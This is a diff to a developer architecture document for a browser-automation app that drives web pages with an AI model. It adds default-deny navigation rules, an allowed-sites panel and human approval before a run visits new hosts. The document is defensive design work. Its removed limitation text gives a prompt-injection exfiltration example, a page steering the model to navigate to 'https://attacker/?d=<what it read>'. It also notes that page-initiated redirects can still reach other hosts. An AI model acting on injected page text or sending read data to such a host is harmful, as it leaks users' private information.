@@ -53,8 +53,9 @@ are worth consulting before you re-derive why something is shaped the way it is.
 (`1` for a per-step trace, `dom` to also dump each step's filtered DOM — see
 §9); `AUTOMATION_INPUT` (`cdp` or `synthetic` to pin one input path,
 default `auto`); `AUTOMATION_BACKEND` (`playwright` — the default — or
-`extension`); `AUTOMATION_NAV_ALLOWLIST` (comma-separated hosts a run may
-navigate to, subdomains included; unset allows every host — see §12); and
+`extension`); `AUTOMATION_NAV_ALLOWLIST` (comma-separated hosts every run may
+also navigate to, subdomains included, on top of each routine's own sites — see
+§8, "navigation is default-deny"); and
 `AUTOMATION_CHROME_PATH` for a Chrome binary outside the standard install
 locations. In dev, `loadEnvFile` reads
 `.env` from the app path at startup and an already-exported shell value wins.
@@ -120,6 +121,7 @@ renderer ──contextBridge──► preload ──ipcRenderer──► main
 | [src/shared/routine-hash.ts](src/shared/routine-hash.ts)                             | `definitionHash`; apart from `routines.ts` because the renderer bundles that file and `node:crypto` cannot resolve there |
 | [src/shared/ipc.ts](src/shared/ipc.ts)                                               | The channel-name map                                             |
 | [src/shared/site-memory.ts](src/shared/site-memory.ts)                               | `SiteFact` shapes, `siteDigest`, `sanitiseLabel` — pure, no Electron, no DB |
+| [src/shared/nav-scope.ts](src/shared/nav-scope.ts)                                   | Which hosts a run may open: `routineHosts`, `hostAllowed`, `normaliseHost`, `addAllowedHost` — pure |
 | [src/main/index.ts](src/main/index.ts)                                               | Boot order, broadcast wiring, teardown                           |
 | [src/main/ipc.ts](src/main/ipc.ts)                                                   | Sender-allowlisted handlers — the whole main-process API surface |
 | [src/main/db/database.ts](src/main/db/database.ts)                                   | Connection, pragmas, versioned migrations                        |
@@ -152,6 +154,7 @@ renderer ──contextBridge──► preload ──ipcRenderer──► main
 | [src/renderer/src/App.tsx](src/renderer/src/App.tsx)                                 | React shell: three rails, the third switched by `View`            |
 | [src/renderer/src/components/](src/renderer/src/components/)                         | One component + CSS module per surface; `ui.tsx` has the primitives |
 | [src/renderer/src/components/SitesView.tsx](src/renderer/src/components/SitesView.tsx) | The site-memory pane: per-origin landmark list, forget/purge controls |
+| [src/renderer/src/components/AllowedSites.tsx](src/renderer/src/components/AllowedSites.tsx) | An automation's "Sites" panel: hosts from its steps, plus the ones the owner adds or removes |
 | [src/renderer/src/state/](src/renderer/src/state/)                                   | Hooks over `window.api`: extension, browser, automations, runs, queue, repairs; plus `useView` |
 | [src/renderer/src/state/useSites.ts](src/renderer/src/state/useSites.ts)             | Renderer site-memory state, refreshed on `sites:changed` and `runs:changed` |
 | [src/renderer/src/lib/run-model.ts](src/renderer/src/lib/run-model.ts)               | Progress events → a run thread, and the per-step spine marks      |
@@ -243,7 +246,9 @@ Line numbers drift; symbol names do not. Search by name.
 | Socket path / version handshake        | `BRIDGE_ENDPOINT`, `EXTENSION_VERSION`       | automation/extension-bridge.ts  |
 | Timed-out-but-maybe-ran                | `StepIndeterminateError`                     | automation/extension-bridge.ts  |
 | DOM squeeze / screenshot squeeze       | `filterDom`, `optimizeScreenshot`            | main/lib/TokenOptimizer.ts      |
-| URL protocol + host allowlist          | `assertNavigable`, `navAllowlist`            | background.js & playwright-session.ts |
+| URL protocol + credential refusal      | `assertNavigable`                            | background.js & playwright-session.ts |
+| Which hosts a run may open             | `routineHosts`, `hostAllowed`, `assertRoutineSite`, `askToVisit`, `NavigationBlockedError` | shared/nav-scope.ts, orchestrator, session.ts |
+| The development host allowlist         | `navAllowlist` (read once in index.ts, passed as `extraHosts`) | playwright-session.ts |
 | Page content fenced as untrusted data  | `PAGE_FENCE_RULE`, `describePage`            | automation/claude-client.ts     |
 | A page impersonating the engine        | `UntrustedPageError`                         | automation/session.ts           |
 | Message ordering, and what bypasses it | `serialize`, `CONTROL_TYPES`                 | extension/background.js         |
@@ -346,6 +351,12 @@ would otherwise be a way past the wrapper entirely.
 **A `StepOutput` carries `via`** — `cdp` or `synthetic`, which input path ran
 the step, or absent for kinds that dispatch no input. It reaches `trace.jsonl`
 through the `outcome` spread and exists so a run can be read back path by path.
+
+**A definition may carry `allowedHosts`** — at most `MAX_ALLOWED_HOSTS` (20) bare
+lower-case hosts the owner lets it open beyond its own `navigate` steps. It is
+validated in `assertRoutineDefinition` (so `updates/`, imports and `userSave` all
+check it), shown on the import review, and edited from the automation's "Sites"
+panel for user routines. It is not part of `definitionHash`, which covers steps.
 
 **Params** are `{{name}}` and substituted only into `navigate.url`, `type.text`,
 `select.value` and `assert.containsText` — never into selectors, so a literal
@@ -510,6 +521,21 @@ when nothing is coming back at all.
   than write plain text when `safeStorage` cannot encrypt (including Linux's
   `basic_text` backend). A packaged build never reads `.env` or the environment
   for the key, and `electron-builder.yml` must not list `.env`.
+- **Navigation is default-deny, and decided in the orchestrator for both
+  backends.** A routine run may `navigate` only to `routineHosts` — the hosts of
+  its own `navigate` steps, filled from the caller's **params only**, plus its
+  `allowedHosts` — and the `extraHosts` from `AUTOMATION_NAV_ALLOWLIST`; a bare
+  entry also covers its subdomains. `assertRoutineSite` checks every navigate the
+  orchestrator sends, repairs and resume replays included, and throws
+  `NavigationBlockedError`, which `isHealable` rejects, so the run ends `error`
+  and nothing reaches the browser. Never fill hosts from the run's `vars`: an
+  `extract` value is page-controlled, and letting it name a host reopens the
+  exfiltration path. A goal run has no fixed sites: the host of every page it is
+  shown joins its set, and before a `navigate` to any other host `askToVisit`
+  parks it through `holdForHuman` (counts toward `MAX_HUMAN_HOLDS` and
+  `human_steps`); Resume allows that host for the rest of the run, Stop ends it
+  without opening it. `PlaywrightSession` now calls `assertNavigable(url, [])`
+  (protocol and embedded credentials only), so the host rule lives in one place.
 - **A dry run never acts.** Every `AutomationSession` the walker touches goes
   through `guardSession`; a new step kind must be added to `READ_ONLY_KINDS` on
   purpose, and until then it is skipped. Reports stay under `userData/dry-runs`
@@ -1132,15 +1158,14 @@ otherwise waste tokens rediscovering.
   isolated-world injection over raw CDP instead of main-world init scripts, a
   scan that also covers child frames, and trusted input inside iframes (today a
   child-frame step falls back to the synthetic path).
-- **The navigation host allowlist reaches the playwright backend only.**
-  `AUTOMATION_NAV_ALLOWLIST` (comma-separated hosts; a bare entry also matches its
-  subdomains) is read by `navAllowlist` in `playwright-session.ts`. **Unset means
-  every host is navigable**, which leaves the exfiltration path open: a page that
-  gets past the fence can still answer `navigate` with
-  `https://attacker/?d=<what it read>`. The extension backend cannot see the
-  variable at all — `background.js` has no env, and passing the list over the
-  bridge handshake is unbuilt — so it enforces protocol and the
-  embedded-credential refusal only. Both backends reject `user:pass@host`.
+- **Only `navigate` steps are held to a run's sites.** The default-deny rule
+  (§8) sees every navigate the orchestrator sends, on both backends, but not a
+  navigation the page makes itself: a clicked link, a submitted form, a script
+  or a redirect can still land on another host, and a goal run then adds that
+  host to its set because it is shown the page. Closing that needs request
+  interception in the browser (playwright `route`, the extension's
+  `declarativeNetRequest`), which is unbuilt. Both backends reject
+  `user:pass@host`.
 - **The prompt fence is a mitigation, not a boundary.** `PAGE_FENCE_RULE` plus the
   per-render random fence in `describePage` means page text can no longer
   *impersonate* harness framing, and the model is told what is data. It does not
